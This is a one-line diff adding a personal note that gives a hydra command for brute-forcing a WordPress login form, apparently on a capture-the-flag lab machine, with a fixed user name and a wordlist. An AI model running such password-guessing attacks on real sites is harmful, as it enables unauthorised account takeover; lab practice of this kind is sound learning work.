@@ -1,0 +1,1 @@
+for wordpress -- hydra -l Elliot -P dic.txt 10.10.197.40 http-post-form "/wp-login.php:log=^USER^&pwd=^PWD^:The password you entered" -t 30
